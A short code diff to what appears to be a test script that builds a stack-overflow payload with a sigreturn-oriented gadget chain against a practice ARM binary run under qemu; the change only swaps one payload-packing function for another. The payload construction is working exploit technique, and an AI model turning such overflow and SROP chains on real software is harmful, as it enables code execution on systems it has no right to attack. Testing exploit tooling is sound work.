@@ -23,7 +23,7 @@ SIGRET = 173
 def run() -> bool:
     elf = ELF(binary("hello_armhf_win"), checksec=False)
     s = elf.symbols
-    payload = flat(b"A" * 264,
+    payload = flat_arch(b"A" * 264,
                    p32(s["armhf_pop_syscall"]), p32(0), p32(0), p32(0), p32(SIGRET),
                    p32(s["armhf_svc_continue"]))
     cmd = ["qemu-arm", "-strace", "-L", "/usr/arm-linux-gnueabihf", binary("hello_armhf_win")]
